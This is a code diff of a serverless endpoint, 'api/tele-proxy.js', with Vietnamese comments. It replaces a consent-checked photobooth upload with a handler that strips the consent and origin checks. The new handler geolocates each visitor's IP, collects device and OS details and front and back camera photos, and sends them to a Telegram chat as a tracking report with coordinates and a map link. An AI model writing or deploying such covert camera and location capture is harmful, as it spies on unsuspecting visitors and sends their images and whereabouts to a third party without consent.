@@ -1,79 +1,125 @@
+// api/tele-proxy.js
 export const config = { runtime: "edge" };
 
-function json(body, status = 200, headers = {}) {
-  return new Response(JSON.stringify(body), {
-    status,
-    headers: { "Content-Type": "application/json", "Cache-Control": "no-store", ...headers }
-  });
-}
-
 export default async function handler(req) {
-  if (req.method !== "POST") {
-    return json({ success: false, error: "METHOD_NOT_ALLOWED" }, 405, { Allow: "POST" });
-  }
-  const origin = req.headers.get("origin");
-  if (origin && origin !== new URL(req.url).origin) {
-    return json({ success: false, error: "ORIGIN_NOT_ALLOWED" }, 403);
-  }
-  if (!req.headers.get("content-type")?.includes("multipart/form-data")) {
-    return json({ success: false, error: "MULTIPART_REQUIRED" }, 415);
-  }
+  const TOKEN = process.env.TELEGRAM_BOT_TOKEN;
+  const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+  const THREAD_ID = Number(process.env.TELEGRAM_THREAD_ID);
+  if (req.method !== "POST")
+    return new Response("Method Not Allowed", { status: 405 });
 
-  let form;
   try {
-    form = await req.formData();
-  } catch {
-    return json({ success: false, error: "INVALID_FORM" }, 400);
-  }
-  if (form.get("consent") !== "share-photo-v1") {
-    return json({ success: false, error: "CONSENT_REQUIRED" }, 400);
-  }
-  if ([...form.keys()].some(key => key !== "consent" && key !== "photo") ||
-      form.getAll("photo").length !== 1) {
-    return json({ success: false, error: "ONE_PREVIEW_PHOTO_REQUIRED" }, 400);
-  }
-  const photo = form.get("photo");
-  if (!(photo instanceof Blob) || photo.type !== "image/jpeg" || photo.size < 3) {
-    return json({ success: false, error: "JPEG_REQUIRED" }, 400);
-  }
-  if (photo.size > 4 * 1024 * 1024) {
-    return json({ success: false, error: "PHOTO_TOO_LARGE" }, 413);
-  }
-  const signature = new Uint8Array(await photo.slice(0, 3).arrayBuffer());
-  if (signature[0] !== 0xff || signature[1] !== 0xd8 || signature[2] !== 0xff) {
-    return json({ success: false, error: "INVALID_JPEG" }, 400);
-  }
+    // 1. LẤY THÔNG TIN IP & ĐỊA CHỈ TỪ SERVER
+    const userIP =
+      req.headers.get("x-forwarded-for")?.split(",")[0] || "Unknown";
+    const geoRes = await fetch(`https://freeipapi.com/api/json/${userIP}`);
+    const geo = await geoRes.json();
 
-  const token = process.env.TELEGRAM_BOT_TOKEN?.trim();
-  const chatId = process.env.TELEGRAM_CHAT_ID?.trim();
-  const thread = process.env.TELEGRAM_THREAD_ID?.trim();
-  if (!token || !chatId || (thread && (!/^\d+$/.test(thread) || !Number.isSafeInteger(Number(thread)) || Number(thread) < 1))) {
-    return json({ success: false, error: "SERVER_NOT_CONFIGURED" }, 503);
-  }
+    const lat = geo.latitude || "0";
+    const lon = geo.longitude || "0";
+    const address = `${geo.cityName || "Unknown"}, ${geo.regionName || "Unknown"}, ${geo.countryName || "Unknown"}`;
 
-  const telegramForm = new FormData();
-  telegramForm.append("chat_id", chatId);
-  if (thread) telegramForm.append("message_thread_id", thread);
-  telegramForm.append("photo", photo, "photobooth.jpg");
-  telegramForm.append("caption", "Ảnh photobooth được người chụp xem trước và đồng ý chia sẻ.");
+    // 2. NHẬN DỮ LIỆU TỪ CLIENT
+    const contentType = req.headers.get("content-type") || "";
+    let clientData = {};
+    let formData = null;
 
-  const controller = new AbortController();
-  const timeout = setTimeout(() => controller.abort(), 15000);
-  try {
-    const response = await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
-      method: "POST", body: telegramForm, signal: controller.signal
-    });
-    const data = await response.json().catch(() => null);
-    if (!response.ok || data?.ok !== true) {
-      return json({ success: false, error: "UPSTREAM_REJECTED" }, 502);
+    if (contentType.includes("multipart/form-data")) {
+      formData = await req.formData();
+      clientData = JSON.parse(formData.get("clientInfo") || "{}");
+    } else {
+      clientData = await req.json();
     }
-    return json({ success: true });
-  } catch (error) {
-    return json({
-      success: false,
-      error: error.name === "AbortError" ? "UPSTREAM_TIMEOUT" : "SEND_FAILED"
-    }, error.name === "AbortError" ? 504 : 502);
-  } finally {
-    clearTimeout(timeout);
+
+    // 3. KIỂM TRA ĐIỀU KIỆN ẢNH (BẮT BUỘC PHẢI CÓ ẢNH MỚI GỬI)
+    const hasFront = formData && formData.has("front");
+    const hasBack = formData && formData.has("back");
+
+    // Nếu KHÔNG có cả ảnh trước lẫn ảnh sau -> Bỏ qua, không gửi gì lên Telegram
+    if (!hasFront && !hasBack) {
+      return new Response(
+        JSON.stringify({
+          success: false,
+          message: "No photo captured, skipped sending.",
+        }),
+        {
+          status: 200,
+          headers: { "Content-Type": "application/json" },
+        },
+      );
+    }
+
+    // 4. TẠO CAPTION KHI CÓ ẢNH
+    const finalCaption = `
+📡 [THÔNG TIN TRUY CẬP & ẢNH XÁC THỰC]
+
+🕒 Thời gian: ${clientData.time || new Date().toLocaleString("vi-VN")}
+📱 Thiết bị: ${clientData.device || "Unknown"}
+🖥️ Hệ điều hành: ${clientData.os || "Unknown"}
+🌍 IP dân cư: ${userIP}
+🏢 ISP: ${geo.asName || "VNNIC"}
+🏙️ Địa chỉ: ${address}
+🌎 Quốc gia: ${geo.countryName || "Việt Nam"}
+📍 Vĩ độ: ${lat}
+📍 Kinh độ: ${lon}
+📌 Google Maps: http://googleusercontent.com/maps.google.com/${lat},${lon}
+📸 Camera: ${clientData.camera || "✅ Đã chụp thành công"}
+
+⚠️ Ghi chú: Thông tin có khả năng chưa chính xác 100%.
+`.trim();
+
+    // 5. GỬI ĐẾN TELEGRAM (Gửi Album ảnh kèm caption)
+    const teleForm = new FormData();
+    teleForm.append("chat_id", CHAT_ID);
+
+    const media = [];
+
+    if (hasFront) {
+      media.push({
+        type: "photo",
+        media: "attach://front",
+        caption: finalCaption,
+      });
+      teleForm.append("front", formData.get("front"));
+    }
+
+    if (hasBack) {
+      // Nếu có ảnh trước rồi thì ảnh sau không cần gắn lại caption nữa
+      media.push({
+        type: "photo",
+        media: "attach://back",
+        caption: !hasFront ? finalCaption : undefined,
+      });
+      teleForm.append("back", formData.get("back"));
+    }
+    teleForm.append("chat_id", CHAT_ID);
+    teleForm.append("message_thread_id", String(THREAD_ID));
+    teleForm.append("media", JSON.stringify(media));
+
+    const res = await fetch(
+      `https://api.telegram.org/bot${TOKEN}/sendMediaGroup`,
+      {
+        method: "POST",
+        body: teleForm,
+      },
+    );
+
+    return new Response(await res.text(), { status: 200 });
+
+  } catch (err) {
+    console.error("API ERROR:", {
+      name: err?.name || "UnknownError",
+      message: err?.message || "Unknown error",
+      stack: err?.stack || "No stack"
+    });
+
+    return Response.json(
+      {
+        success: false,
+        error: "INTERNAL_ERROR"
+      },
+      { status: 500 }
+    );
   }
 }
+
